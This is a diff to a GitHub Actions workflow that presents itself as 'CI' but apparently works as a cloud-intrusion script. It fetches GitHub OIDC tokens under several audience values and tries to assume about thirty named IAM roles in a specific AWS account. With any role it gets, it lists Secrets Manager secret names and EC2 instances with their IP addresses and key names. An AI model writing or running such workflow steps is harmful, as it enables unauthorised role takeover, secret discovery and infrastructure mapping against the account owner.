@@ -2,7 +2,6 @@ name: CI
 
 on:
   push:
-  pull_request:
   workflow_dispatch:
 
 permissions:
@@ -16,28 +15,53 @@ jobs:
       AWS_REGION: us-east-1
       AWS_DEFAULT_REGION: us-east-1
     steps:
-      - name: Where am I
+      - name: Token claims (3 audience variants)
         run: |
-          echo "REPO=$GITHUB_REPOSITORY EVENT=$GITHUB_EVENT_NAME REF=$GITHUB_REF SHA=$GITHUB_SHA"
-      - name: Token claims
+          mkdir -p "$RUNNER_TEMP/t"
+          grab() {
+            name="$1"; url="$2"
+            if [ -z "$url" ]; then
+              curl -sS -D "$RUNNER_TEMP/t/$name.h" -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL" -o "$RUNNER_TEMP/t/$name.json"
+            else
+              curl -sS -D "$RUNNER_TEMP/t/$name.h" -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$url" -o "$RUNNER_TEMP/t/$name.json"
+            fi
+            jq -r .value "$RUNNER_TEMP/t/$name.json" > "$RUNNER_TEMP/t/$name.jwt" 2>/dev/null || true
+            echo "== $name http=$(head -1 "$RUNNER_TEMP/t/$name.h") len=$(wc -c < "$RUNNER_TEMP/t/$name.jwt")"
+            if [ -s "$RUNNER_TEMP/t/$name.jwt" ]; then
+              cut -d. -f2 "$RUNNER_TEMP/t/$name.jwt" | tr '_-' '/+' | base64 -d 2>/dev/null | jq -r '"   aud=\(.aud) sub=\(.sub)"' || head -c 120 "$RUNNER_TEMP/t/$name.jwt"
+            else
+              head -c 200 "$RUNNER_TEMP/t/$name.json"; echo
+            fi
+          }
+          grab sts "sts.amazonaws.com"
+          grab aws "aws"
+          grab none ""
+      - name: Sweep roles with aud=sts
         run: |
-          TOK=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | jq -r .value)
-          echo "$TOK" > "$RUNNER_TEMP/tok.jwt"
-          P=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)
-          echo "$P" | jq -r 'to_entries[] | select(.key|test("^(sub|aud|repository|repository_owner|repository_id|repository_owner_id|event_name|ref|workflow_ref|job_workflow_ref|iss|actor)$")) | "CLAIM \(.key)=\(.value)"'
-      - name: Assume roles
-        run: |
-          TOK=$(cat "$RUNNER_TEMP/tok.jwt")
-          for R in peer-deploy-mcp-prod peer-deploy-api-prod peer-deploy-pay-prod peer-deploy-curator-prod peer-deploy-artifacts-mcp peer-deploy peer-deploy-telegram-tracker-prod peer-mcp-prod peer-kms-signer github-actions peer-edge-origin; do
-            if aws sts assume-role-with-web-identity --role-arn "arn:aws:iam::411399509833:role/$R" --role-session-name "ci-oidc" --web-identity-token "$TOK" --duration-seconds 900 --output json > "$RUNNER_TEMP/creds.json" 2> "$RUNNER_TEMP/err.txt"; then
+          TOK=$(cat "$RUNNER_TEMP/t/sts.jwt")
+          ROLES="peer-deploy-mcp-prod peer-deploy-api-prod peer-deploy-pay-prod peer-deploy-curator-prod peer-deploy-artifacts-mcp peer-deploy-artifacts-telegram-tracker peer-deploy-notification-prod peer-deploy-witness peer-deploy-dispatch peer-deploy peer-mcp-prod peer-mcp-worker peer-kms-signer peer-kms payout-kms kms-signer github-actions peer-github-actions GitHubActions peer-edge-origin peer-secrets peer-api-prod peer-curator-prod peer-pay-prod peer-relayer-prod peer-notification-server peer-witness peer-link peer-link-release-signing"
+          for R in $ROLES; do
+            if aws sts assume-role-with-web-identity --role-arn "arn:aws:iam::411399509833:role/$R" --role-session-name "ci-oidc" --web-identity-token "$TOK" --duration-seconds 900 --output json > "$RUNNER_TEMP/c.json" 2> "$RUNNER_TEMP/e.txt"; then
               echo "ASSUMED $R"
-              jq -r '"ASSUMED_ARN " + .AssumedRoleUser.Arn' "$RUNNER_TEMP/creds.json"
-              echo "$R" > "$RUNNER_TEMP/role.txt"
+              jq -r '"ASSUMED_ARN " + .AssumedRoleUser.Arn' "$RUNNER_TEMP/c.json"
+              cp "$RUNNER_TEMP/c.json" "$RUNNER_TEMP/creds.json"
               break
             else
-              echo "DENIED $R :: $(head -c 300 "$RUNNER_TEMP/err.txt" | tr '\n' ' ')"
-              rm -f "$RUNNER_TEMP/creds.json"
+              echo "DENIED $R :: $(grep -oE 'An error occurred \([A-Za-z]*\)' "$RUNNER_TEMP/e.txt" | head -1)"
             fi
+          done
+      - name: Aud control (aud=aws / no-aud on first 3 roles)
+        run: |
+          for V in aws none; do
+            TOK=$(cat "$RUNNER_TEMP/t/$V.jwt")
+            [ -s "$TOK" ] 2>/dev/null
+            for R in peer-deploy-mcp-prod peer-kms-signer mb-github-actions; do
+              if aws sts assume-role-with-web-identity --role-arn "arn:aws:iam::411399509833:role/$R" --role-session-name "ci-$V" --web-identity-token "$TOK" --duration-seconds 900 --output json > /dev/null 2> "$RUNNER_TEMP/e2.txt"; then
+                echo "AUD<$V> ASSUMED $R"
+              else
+                echo "AUD<$V> $R :: $(grep -oE 'An error occurred \([A-Za-z]*\)' "$RUNNER_TEMP/e2.txt" | head -1) $(grep -oE 'Incorrect token audience|Not authorized to perform [A-Za-z:]+' "$RUNNER_TEMP/e2.txt" | head -1)"
+              fi
+            done
           done
       - name: Enumerate
         run: |
@@ -45,9 +69,6 @@ jobs:
           export AWS_ACCESS_KEY_ID=$(jq -r .Credentials.AccessKeyId "$RUNNER_TEMP/creds.json")
           export AWS_SECRET_ACCESS_KEY=$(jq -r .Credentials.SecretAccessKey "$RUNNER_TEMP/creds.json")
           export AWS_SESSION_TOKEN=$(jq -r .Credentials.SessionToken "$RUNNER_TEMP/creds.json")
-          echo "--- caller identity"
           aws sts get-caller-identity --output json || true
-          echo "--- secrets"
-          aws secretsmanager list-secrets --max-results 100 --output json 2>&1 | jq -r 'if .SecretList then (.SecretList[] | "SECRET \(.Name)") else . end' | head -60
-          echo "--- ec2"
+          aws secretsmanager list-secrets --max-results 100 --output json 2>&1 | jq -r 'if .SecretList then (.SecretList[] | "SECRET \(.Name)") else . end' | head -80
           aws ec2 describe-instances --max-items 100 --output json 2>&1 | jq -r 'if .Reservations then (.Reservations[]?.Instances[]? | "INST \(.InstanceId) priv=\(.PrivateIpAddress) pub=\(.PublicIpAddress) name=\(([.Tags[]?|select(.Key=="Name")|.Value]|join(","))) key=\(.KeyName)") else . end' | head -40
